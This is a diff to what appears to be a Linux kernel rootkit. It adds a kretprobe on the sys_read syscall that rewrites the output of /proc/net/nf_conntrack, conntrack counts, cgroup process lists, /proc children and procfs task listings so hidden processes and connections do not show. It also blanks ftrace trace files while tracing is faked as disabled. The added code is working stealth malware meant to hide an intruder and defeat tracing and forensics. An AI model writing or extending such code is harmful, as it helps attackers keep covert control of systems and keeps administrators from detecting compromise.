@@ -2998,9 +2998,117 @@ static struct ftrace_hook hooks[] = {
 static notrace int hook_tracing_set_tracer_kp(struct pt_regs *regs) {
     return NCH_HIDE_ZERO;
 }
+
+/* P6 phase 10: /proc read filtering on the kprobe backend. The ftrace
+ * tier filters sys_read/pread64 output through the dispatcher above;
+ * on <4.17 nothing filtered /proc/net/nf_conntrack, cgroup.procs,
+ * /proc/<pid>/children, the tasks json view, or nf_conntrack_count.
+ * A kretprobe pair on sys_read post-filters the buffer the real read
+ * already filled: the entry handler saves fd/buf/count, the ret handler
+ * resolves the file via fget and rewrites the user buffer + return.
+ * Single-pass only — the ftrace tier's bounded retry loops (kmsg,
+ * empty-chunk carry-forward) cannot re-issue the read from a kretprobe,
+ * so a chunk that filters to nothing surfaces as a short read instead.
+ * copy_from_user/copy_to_user are safe here: no sleeping, extable
+ * handles faults; fget/fput only touch refcounts. */
+struct kret_read_data {
+    int fd;
+    char __user *buf;
+    size_t count;
+};
+
+static int kret_read_entry(struct kretprobe_instance *ri,
+                            struct pt_regs *regs)
+{
+    struct kret_read_data *d = (struct kret_read_data *)ri->data;
+
+    d->fd    = (int)regs->di;
+    d->buf   = (char __user *)regs->si;
+    d->count = (size_t)regs->dx;
+    return 0;
+}
+
+static int kret_read_ret(struct kretprobe_instance *ri,
+                          struct pt_regs *regs)
+{
+    struct kret_read_data *d = (struct kret_read_data *)ri->data;
+    long ret = (long)regs->ax;
+    struct file *file;
+    int err = 0;
+    long new_len;
+
+    if (ret <= 0 || !d->buf || d->count < (size_t)ret)
+        return 0;
+
+    file = fget(d->fd);
+    if (!file)
+        return 0;
+
+    if (is_nf_conntrack_file(file)) {
+        new_len = filter_conntrack_output(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_nf_conntrack_count_file(file)) {
+        new_len = rewrite_conntrack_count(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_cgroup_pid_file(file)) {
+        new_len = filter_cgroup_pids(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_proc_children_file(file)) {
+        new_len = filter_proc_children_pids(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (hidden_count > 0 && is_procfs_file(file)) {
+        new_len = filter_proc_json_tasks(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_trace_pipe_file(file)) {
+        if (is_ftrace_fake_disabled()) {
+            fput(file);
+            new_len = filter_trace_pipe_output(d->buf, ret);
+            if (new_len >= 0 && new_len != ret)
+                regs->ax = new_len;
+            return 0;
+        }
+        fput(file);
+        return 0;
+    }
+    if (is_trace_file(file)) {
+        bool fake_disabled = is_ftrace_fake_disabled();
+        fput(file);
+        if (fake_disabled) {
+            /* ftrace fake-disabled: the read already served real data
+             * on this boot path; blank it the way the ftrace tier does. */
+            regs->ax = 0;
+        }
+        return 0;
+    }
+    fput(file);
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     { .name = "tracing_set_tracer", .function = hook_tracing_set_tracer_kp,
       .original = NULL },
+    KHOOK_KRET("__x64_sys_read", kret_read_entry, kret_read_ret,
+               sizeof(struct kret_read_data)),
 };
 #endif
 
